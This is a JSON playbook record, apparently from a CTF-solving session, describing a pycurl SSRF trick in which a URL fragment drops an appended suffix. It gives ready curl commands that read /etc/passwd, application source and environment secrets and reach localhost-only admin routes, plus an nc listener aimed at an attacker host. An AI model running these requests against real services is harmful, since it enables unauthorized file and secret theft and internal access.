@@ -1,0 +1,352 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "pycurl-ssrf-file-read-fragment-truncation",
+  "technique_id": "TECH-1C60B2149F164846",
+  "name": "pycurl SSRF file read with fragment truncation",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "ssrf",
+  "platform": "Flask/pycurl URL fetchers",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "pycurl",
+    "Flask",
+    "SSRF",
+    "file://"
+  ],
+  "description": "A server-side fetcher such as pycurl builds a URL from a user-controlled server/host parameter plus a fixed path suffix. Supplying file:///path# makes the # start a fragment, so the appended suffix is ignored and the local file is returned. The same trick reaches localhost-only routes with http://localhost:PORT/route#.",
+  "concept": "Turn a URL-fetch SSRF into arbitrary local file read and localhost route access.",
+  "objective": "Turn a URL-fetch SSRF into arbitrary local file read and localhost route access.",
+  "prerequisites": [],
+  "indicators": [
+    "server/url/host parameter",
+    "fixed appended path",
+    "pycurl or similar URL library",
+    "Werkzeug/Flask debug mode"
+  ],
+  "flag_method": {
+    "method": "Use the fragment to drop the appended suffix, read local files, and reach localhost routes.",
+    "location": "Server filesystem and internal routes",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "URL concatenation plus a user-controlled scheme turns SSRF into local file read.",
+    "The # fragment is an easy way to ignore a server-appended path suffix.",
+    "pycurl supports file:// and many other schemes; allowlist http/https."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-03"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Plant Photographer: file:///usr/src/app/app.py%23 read the Flask source and API key, and http://localhost:8087/admin%23 read the localhost-only admin PDF.",
+    "evidence": "Direct source and PDF reads through the /download SSRF. No live flags are stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-03T05:05:21.272907+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Plant Photographer: file:///usr/src/app/app.py%23 read the Flask source and API key, and http://localhost:8087/admin%23 read the localhost-only admin PDF. Direct source and PDF reads through the /download SSRF. No live flags are stored here.",
+  "when": {
+    "signals": [
+      "download/image proxy endpoint with a server parameter",
+      "URL suffix appended by the server",
+      "pycurl error pages or debug tracebacks"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "probe",
+      "order": 1,
+      "phase": "recon",
+      "title": "Observe the constructed URL",
+      "action": "Point the parameter at a listener and inspect the request path; it reveals the fixed suffix the app appends.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nc -lvnp 9000  # then curl 'http://TARGET/download?server=http://ATTACKER:9000&id=1'",
+      "commands": [
+        {
+          "shell": "nc -lvnp 9000  # then curl 'http://TARGET/download?server=http://ATTACKER:9000&id=1'",
+          "description": "",
+          "expected": "A request for /public-docs-.../1.pdf or a similar fixed suffix."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A request for /public-docs-.../1.pdf or a similar fixed suffix.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Trigger a non-integer id to get a Werkzeug traceback showing the source.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "file",
+      "order": 2,
+      "phase": "exploit",
+      "title": "Read a local file with file:// and a fragment",
+      "action": "Set the server to file:///path followed by %23 (#). The fragment starts before the appended suffix, so pycurl opens the file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl 'http://TARGET/download?server=file:///etc/passwd%23&id=1'",
+      "commands": [
+        {
+          "shell": "curl 'http://TARGET/download?server=file:///etc/passwd%23&id=1'",
+          "description": "",
+          "expected": "The contents of /etc/passwd."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The contents of /etc/passwd.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try file://localhost/path, or URL-encode the # as %23.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "source",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Read the application source and secrets",
+      "action": "Read /proc/self/cmdline, /proc/self/cwd/app.py, and config files to find routes, hardcoded keys, and the real listening port.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl 'http://TARGET/download?server=file:///usr/src/app/app.py%23&id=1'",
+      "commands": [
+        {
+          "shell": "curl 'http://TARGET/download?server=file:///usr/src/app/app.py%23&id=1'",
+          "description": "",
+          "expected": "Flask source with routes, hardcoded headers, and debug settings."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flask source with routes, hardcoded headers, and debug settings.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read /proc/self/environ and /proc/self/maps.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "localhost",
+      "order": 4,
+      "phase": "post",
+      "title": "Reach localhost-only routes",
+      "action": "Use http://localhost:PORT/route# to bypass IP checks on internal admin endpoints.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl 'http://TARGET/download?server=http://localhost:8087/admin%23&id=1'",
+      "commands": [
+        {
+          "shell": "curl 'http://TARGET/download?server=http://localhost:8087/admin%23&id=1'",
+          "description": "",
+          "expected": "The localhost-gated admin response/PDF."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The localhost-gated admin response/PDF.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try 127.0.0.1, [::1], or the port from the source.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "probe",
+      "order": 1,
+      "phase": "recon",
+      "title": "Observe the constructed URL",
+      "action": "Point the parameter at a listener and inspect the request path; it reveals the fixed suffix the app appends.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nc -lvnp 9000  # then curl 'http://TARGET/download?server=http://ATTACKER:9000&id=1'",
+      "commands": [
+        {
+          "shell": "nc -lvnp 9000  # then curl 'http://TARGET/download?server=http://ATTACKER:9000&id=1'",
+          "description": "",
+          "expected": "A request for /public-docs-.../1.pdf or a similar fixed suffix."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A request for /public-docs-.../1.pdf or a similar fixed suffix.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Trigger a non-integer id to get a Werkzeug traceback showing the source.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "file",
+      "order": 2,
+      "phase": "exploit",
+      "title": "Read a local file with file:// and a fragment",
+      "action": "Set the server to file:///path followed by %23 (#). The fragment starts before the appended suffix, so pycurl opens the file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl 'http://TARGET/download?server=file:///etc/passwd%23&id=1'",
+      "commands": [
+        {
+          "shell": "curl 'http://TARGET/download?server=file:///etc/passwd%23&id=1'",
+          "description": "",
+          "expected": "The contents of /etc/passwd."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The contents of /etc/passwd.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try file://localhost/path, or URL-encode the # as %23.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "source",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Read the application source and secrets",
+      "action": "Read /proc/self/cmdline, /proc/self/cwd/app.py, and config files to find routes, hardcoded keys, and the real listening port.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl 'http://TARGET/download?server=file:///usr/src/app/app.py%23&id=1'",
+      "commands": [
+        {
+          "shell": "curl 'http://TARGET/download?server=file:///usr/src/app/app.py%23&id=1'",
+          "description": "",
+          "expected": "Flask source with routes, hardcoded headers, and debug settings."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flask source with routes, hardcoded headers, and debug settings.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read /proc/self/environ and /proc/self/maps.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "localhost",
+      "order": 4,
+      "phase": "post",
+      "title": "Reach localhost-only routes",
+      "action": "Use http://localhost:PORT/route# to bypass IP checks on internal admin endpoints.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl 'http://TARGET/download?server=http://localhost:8087/admin%23&id=1'",
+      "commands": [
+        {
+          "shell": "curl 'http://TARGET/download?server=http://localhost:8087/admin%23&id=1'",
+          "description": "",
+          "expected": "The localhost-gated admin response/PDF."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The localhost-gated admin response/PDF.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try 127.0.0.1, [::1], or the port from the source.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "nc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-03T05:05:21.273189+00:00",
+  "updated_at": "2026-12-03T05:05:21.305817+00:00"
+}
